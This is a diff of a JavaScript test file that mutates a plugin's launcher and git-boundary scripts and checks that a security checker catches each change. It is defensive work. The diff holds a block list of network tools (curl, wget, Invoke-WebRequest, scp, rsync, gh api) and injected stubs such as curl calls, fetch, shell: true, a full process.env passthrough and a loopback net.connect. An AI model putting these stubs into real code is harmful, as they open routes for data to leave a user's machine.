+  ['process: ' + boundary + ' declaration const env', swap(boundary, 'filter(([key]) => !/^(?:GIT_|LC_ALL$)/i.test(key))', 'filter(() => true)')],
+  ['process: ' + boundary + ' declaration Object.assign', swap(boundary, "GIT_ALLOW_PROTOCOL: 'none'", "GIT_ALLOW_PROTOCOL: 'ssh'")],
+  ['process: ' + boundary + ' declaration if (index)', swap(boundary, 'env.GIT_INDEX_FILE = index', "env.GIT_INDEX_FILE = join(root, '.git/index')")],
+  [['process: ' + boundary + ' unexpected', 'cwd: dirname(root)'], swap(boundary, 'cwd: here,', 'cwd: dirname(root),')],
+  [['process: ' + boundary + ' unexpected', "'--git-dir=' + join(root, '.git')"], swap(boundary, "'--git-dir=' + gitdir,", "'--git-dir=' + join(root, '.git'),")],
+  [['process: ' + boundary + ' unexpected', "'-z', '--others'"], swap(boundary, "'ls-files', '-z',", "'ls-files', '-z', '--others',")],
+  ['import: ' + local, swap(local, "import { gitProblem } from './git-boundary.mjs'\n", '')],
+  ['process: ' + local + ' declaration const problem', swap(local, 'const problem = gitProblem(root)', 'const problem = undefined')],
+  ['process: ' + setupCheck + ' declaration if (problem)', swap(setupCheck, 'if (problem) throw Error(problem)', '')],
   ['process: ' + setupCheck + ' declaration const requirements',
     swap(setupCheck, "join(scripts, 'requirements.txt')", "join(process.cwd(), 'requirements.txt')")],
   ['process: ' + setupCheck + ' declaration const probe', swap(setupCheck, '"ensurepip":', '"pip":')],
@@ -674,10 +1358,45 @@ const controls = [
   [['process: ' + setupCheck + ' unexpected', "'install', 'chromium')"], swap(setupCheck, "'--only-shell', ", '')],
   [['process: ' + setupCheck + ' unexpected', "['-X', 'utf8', '-c', probe]"],
     swap(setupCheck, "['-I', '-X', 'utf8', '-c', probe]", "['-X', 'utf8', '-c', probe]")],
-  ['process: ' + local + ' declaration const trusted',
-    swap(local, 'const trusted = dirname(fileURLToPath(import.meta.url))', 'const trusted = process.cwd()')],
   ['process: ' + local + ' execFileSync count', add(local, '\nconst x = execFileSync\n')],
   ['process: ' + setupCheck + ' execFileSync count', add(setupCheck, '\nconst x = execFileSync\n')],
+  // The launcher of the capture: what it loads, what it starts and with what.
+  ['import: ' + launcher, add(launcher, "\nimport { request } from 'node:http'\n")],
+  ['import: ' + launcher, swap(launcher, '{ execFileSync, spawnSync }', '{ execFileSync, spawnSync, spawn }')],
+  [codeFinding(launcher, /\bfetch\b/), add(launcher, "\nawait fetch('x')\n")],
+  ['process: ' + launcher + " unexpected execFileSync('curl', [])", add(launcher, "\nexecFileSync('curl', [])\n")],
+  ['process: ' + launcher + " unexpected spawnSync('curl', [])", add(launcher, "\nspawnSync('curl', [])\n")],
+  ['process: ' + launcher + ' execFileSync count', add(launcher, '\nconst x = execFileSync\n')],
+  ['process: ' + launcher + ' spawnSync count', add(launcher, '\nconst x = spawnSync\n')],
+  // Only the verify action may run before Python. Setup would download.
+  [['process: ' + launcher + ' unexpected', "'setup', '--project-root'"], swap(launcher, "'verify', ", "'setup', ")],
+  [['process: ' + launcher + ' unexpected', "report.python, ['-S'"], swap(launcher, "['-I', ", '[')],
+  [['process: ' + launcher + ' unexpected', "['-I', '-B'"], swap(launcher, "'-S', ", '')],
+  [['process: ' + launcher + ' unexpected', "'-S', '-X'"], swap(launcher, "'-B', ", '')],
+  [['process: ' + launcher + ' unexpected', 'shell: true'], swap(launcher, 'timeout: remaining, ', 'timeout: remaining, shell: true, ')],
+  [['process: ' + launcher + ' unexpected', "'--project-root', root], { cwd: here"], swap(launcher, 'Math.min(300000, left())', '600000')],
+  [['process: ' + launcher + ' unexpected', 'timeout: remaining, windowsHide'], swap(launcher, "killSignal: 'SIGKILL', ", '')],
+  ['process: ' + launcher + ' declaration const budget', swap(launcher, 'const budget = 540000', 'const budget = 900000')],
+  [['process: ' + launcher + ' unexpected', 'cwd: root, env: passed()'],
+    swap(launcher, 'cwd: here, env: passed(),', 'cwd: root, env: passed(),')],
+  [['process: ' + launcher + ' unexpected', 'cwd: request.root'],
+    swap(launcher, 'cwd: here, env: { ...passed()', 'cwd: request.root, env: { ...passed()')],
+  [['process: ' + launcher + ' unexpected', 'env: process.env, encoding'],
+    swap(launcher, 'env: passed(), encoding', 'env: process.env, encoding')],
+  [['process: ' + launcher + ' unexpected', '...process.env'],
+    swap(launcher, 'env: { ...passed(), ', 'env: { ...process.env, ')],
+  ['process: ' + launcher + ' declaration const inherited', swap(launcher, "'LC_ALL', ", "'LC_ALL', 'NODE_OPTIONS', ")],
+  ['process: ' + launcher + ' declaration const passed', swap(launcher, 'inherited.some(name', 'true || inherited.some(name')],
+  ['process: ' + launcher + ' declaration const windows',
+    swap(launcher, "const windows = process.platform === 'win32'", 'const windows = true')],
+  ['process: ' + launcher + ' declaration const here',
+    swap(launcher, 'const here = dirname(fileURLToPath(import.meta.url))', 'const here = process.cwd()')],
+  ['process: ' + launcher + ' declaration const setup',
+    swap(launcher, "join(here, '../../../../../references/scripts/setup')", "join(process.cwd(), 'setup')")],
+  ['process: ' + launcher + ' declaration process.env.NoDefaultCurrentDirectoryInExePath',
+    swap(launcher, "process.env.NoDefaultCurrentDirectoryInExePath = '1'\n", '')],
+  ['process: ' + launcher + ' declaration const shells',
+    swap(launcher, "'chrome-headless-shell-win64/chrome-headless-shell.exe'", "'chrome-win64/chrome.exe'")],
   [wordFinding(skillFile, /DesignSync/i), add(skillFile, '\nDesignSync\n')],
   [wordFinding(procedure, externalWords[1]), add(procedure, '\nfinalize_plan\n')],
   [wordFinding(mockRules, /claude\.ai\/design/i), add(mockRules, '\nclaude.ai/design\n')],
@@ -688,6 +1407,12 @@ const controls = [
   [wordFinding(skillFile, /\bWebSearch\b/i), add(skillFile, '\nWebSearch\n')],
   [wordFinding(skillFile, /playwright/i), add(skillFile, '\nplaywright\n')],
   [wordFinding(procedure, /pip\s+install/i), add(procedure, '\npip install requests\n')],
+  // Of the mock-capture documents only setup.md and README.md may name the capture tools, and other external
+  // words stay banned there.
+  [wordFinding(captureSkill, /playwright/i), add(captureSkill, '\nplaywright\n')],
+  [wordFinding(captureProcedures, /pip\s+install/i), add(captureProcedures, '\npip install requests\n')],
+  [wordFinding(captureSetup, /\bpip3\s+install\b/i), add(captureSetup, '\npip3 install requests\n')],
+  [wordFinding('skills/mock-capture/README.md', /\bcurl\b/i), add('skills/mock-capture/README.md', '\ncurl -s x\n')],
   ...[['web_search', /\bweb_search\b/i], ['curl -s x', /\bcurl\b/i], ['wget x', /\bwget\b/i],
     ['Invoke-WebRequest x', /\bInvoke-WebRequest\b/i], ['Invoke-RestMethod x', /\bInvoke-RestMethod\b/i],
     ['gh api repos/x', /\bgh\s+api\b/i], ['scp a b:', /\bscp\b/i], ['rsync -a a b', /\brsync\b/i],
@@ -715,11 +1440,13 @@ const controls = [
     add(evalCase, '\n[outside](../../../../outside.md)\n')(dir)
   }],
   ...[['bridge-init', 0], ['bridge-mock', 1], ['bridge-pull', 3], ['bridge-push', 5], ['bridge-status', 6],
-    ['local-design', 4]].map(([skill, n]) => ['principle: skills/' + skill + '/SKILL.md ' + principles[n],
+    ['local-design', 4], ['mock-capture', 2]].map(([skill, n]) => ['principle: skills/' + skill + '/SKILL.md ' + principles[n],
     swap('skills/' + skill + '/SKILL.md', principles[n], '')]),
   ['principle: ' + procedure + ' ' + principles[2], swap(procedure, principles[2], '')],
   ['principle: skills/bridge-status/SKILL.md ' + principles[3],
-    swap('skills/bridge-status/SKILL.md', '## 重要な制約', '## 注意')]
+    swap('skills/bridge-status/SKILL.md', '## 重要な制約', '## 注意')],
+  ['reason: ' + captureSetup + ' It has linx', swap(captureSetup, '`It has links`', '`It has linx`')],
+  ['reason: ' + captureSetup + ' It has links', swap(setupCheck, "'It has links: '", "'It holds links: '")]
 ]
 assert.deepEqual(broken().found, [])
 for (const [i, [expected, change, executable]] of controls.entries()) {
@@ -733,6 +1460,8 @@ assert.deepEqual(broken(dir => {
   add('README.md', '\nplaywright と pip install\ngit clone https://github.com/dmajima/claude-plugins.git x\n' +
     '`%LOCALAPPDATA%\\ms-playwright`\n')(dir)
   add('references/scripts/CLAUDE.md', '\nplaywright と pip install\n')(dir)
+  add(captureSetup, '\nplaywright と pip install\n')(dir)
+  add('skills/mock-capture/README.md', '\nplaywright と pip install\n')(dir)
   add(evalCase, '\nDesignSync と claude.ai/design と https://example.invalid\n')(dir)
   add('skills/local-design/evals/README.md', '\ncurl と scp\n')(dir)
   add(skillFile, '\nClaude Design との同期や送信はしない\n')(dir)
@@ -788,5 +1517,15 @@ const leak = broken(swap(local, "import { parseArgs } from 'node:util'\n",
   "import { parseArgs } from 'node:util'\nimport { connect } from 'node:net'\ntry { connect(9, '127.0.0.1') } catch {}\n"))
 assert.ok(leak.found.includes('import: ' + local))
 assert.throws(() => run('status', { ...absent, tool: join(leak.dir, local) }), /network blocked: net\.connect/)
+// Each of these checks of git-boundary.mjs is what refuses its case: a copy without it lets the case through.
+// None of these cases reaches another machine without the check.
+function bears(from, to, reason, target = root) {
+  run('status', { ...absent, target, fail: reason })
+  run('status', { ...absent, target, tool: join(broken(swap(boundary, from, to)).dir, local) })
+}
+writeFileSync(commondir, '//./design-bridge-none\n')
+bears("join(gitdir, 'commondir')", "join(gitdir, 'not-read')", /network path/)
+rmSync(commondir)
+bears('  checkGitDirectory(gitdir, common)\n', '', /lacks HEAD/, bareRoot)
 rmSync(copies, { recursive: true, force: true, maxRetries: 5, retryDelay: 200 })
 console.log('PASS no external route:', controls.length, 'broken copies rejected, network preload verified')
